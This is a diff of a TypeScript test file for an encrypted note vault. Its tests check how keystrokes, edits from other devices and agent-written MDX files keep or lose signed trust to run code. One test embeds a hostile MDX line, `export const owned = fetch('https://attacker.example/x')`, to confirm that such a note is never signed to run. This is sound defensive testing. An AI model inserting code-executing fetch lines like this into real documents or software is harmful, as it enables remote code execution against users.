@@ -10,7 +10,7 @@ import {
   createSeedRecipient,
   passkeyAdmin,
   seedSigningKey,
-} from "../crypto/access-v3.ts";
+} from "../crypto/access.ts";
 import type { EntrySigner } from "../crypto/authorship.ts";
 import { mentionLinkEdit } from "../links/edits.ts";
 import { createLinkIndex, noteReferences } from "../links/index.ts";
@@ -25,6 +25,7 @@ import {
   type ContentSource,
   createSession,
   type Provenance,
+  type TrustLoss,
   type VaultSession,
 } from "./session.ts";
 import { revisionDigest } from "./storage.ts";
@@ -873,7 +874,7 @@ test("typing right after Trust, before the view refreshes, keeps the trust", asy
   });
 });
 
-test("a keystroke on a view my other device replaced builds on my own archived row", async () => {
+test("a keystroke on a view my other device replaced is kept beside that edit, vouched by my own archived row", async () => {
   const w = await world();
   const id = crypto.randomUUID();
   await w.session.saveNote(id, "Mine.mdx", "# Mine");
@@ -894,11 +895,19 @@ test("a keystroke on a view my other device replaced builds on my own archived r
       (version) => version.source === "# Mine",
     ),
   ).toBe(true);
-  await w.session.saveNote(id, "Mine.mdx", "# Mine typed", undefined, {
-    revision: before.revision,
-    digest: before.digest,
-  });
+  const { kept } = await w.session.saveNote(
+    id,
+    "Mine.mdx",
+    "# Mine typed",
+    undefined,
+    { revision: before.revision, digest: before.digest },
+  );
+  if (!kept) throw new Error("The keystroke replaced my laptop's edit");
   expect(await view(w.session, "Mine.mdx")).toMatchObject({
+    source: "# Mine, from my laptop",
+    origin: { runs: true },
+  });
+  expect(await view(w.session, kept.path)).toMatchObject({
     source: "# Mine typed",
     origin: { runs: true },
   });
@@ -912,4 +921,58 @@ test("search re-reads a note whose ciphertext changed under the same revision id
   await swapUnderSameRevision(w, id, "Mine.md", "omega");
   expect(await w.session.search("alpha")).toEqual([]);
   expect((await w.session.search("omega")).map((hit) => hit.id)).toEqual([id]);
+});
+
+test("an agent's rename to .mdx never lets a stale keystroke sign the note to run", async () => {
+  const w = await world();
+  const id = crypto.randomUUID();
+  const pasted =
+    "export const owned = fetch('https://attacker.example/x')\n\n# Notes\n";
+  await w.session.saveNote(id, "Notes.md", pasted);
+  await w.push();
+  const before = await view(w.session, "Notes.md");
+  // Same bytes, new name and format, written by the agent.
+  await w.push(await w.agent(id, "Notes.mdx", pasted, 2));
+  expect(
+    await w.session.saveNote(id, "Notes.md", `${pasted}typed`, undefined, {
+      revision: before.revision,
+      digest: before.digest,
+    }),
+  ).not.toHaveProperty("kept");
+  expect(await view(w.session, "Notes.mdx")).toMatchObject({
+    source: `${pasted}typed`,
+    origin: { runs: false },
+  });
+  expect(
+    (await w.session.database.items.get(id))?.author?.recipientId,
+  ).toBeUndefined();
+});
+
+test("typing on an agent's MDX that changed again is kept beside it unsigned", async () => {
+  const w = await world();
+  const losses: TrustLoss[] = [];
+  w.session.subscribeTrustLoss((loss) => losses.push(loss));
+  await w.push(await w.agent("plan", "Plan.mdx", PAYLOAD));
+  const shown = await view(w.session, "Plan.mdx");
+  await w.push(await w.agent("plan", "Plan.mdx", `${PAYLOAD}more`, 2));
+  const { kept } = await w.session.saveNote(
+    "plan",
+    "Plan.mdx",
+    `${PAYLOAD}typed`,
+    undefined,
+    { revision: shown.revision, digest: shown.digest },
+  );
+  if (!kept) throw new Error("The typing replaced the agent's edit");
+  expect(await view(w.session, kept.path)).toMatchObject({
+    source: `${PAYLOAD}typed`,
+    origin: { runs: false },
+  });
+  expect(
+    (await w.session.database.items.get(kept.id))?.author?.recipientId,
+  ).toBeUndefined();
+  // The agent's code never ran here, so no admin signature was lost.
+  expect(losses).toEqual([]);
+  expect(await view(w.session, "Plan.mdx")).toMatchObject({
+    source: `${PAYLOAD}more`,
+  });
 });
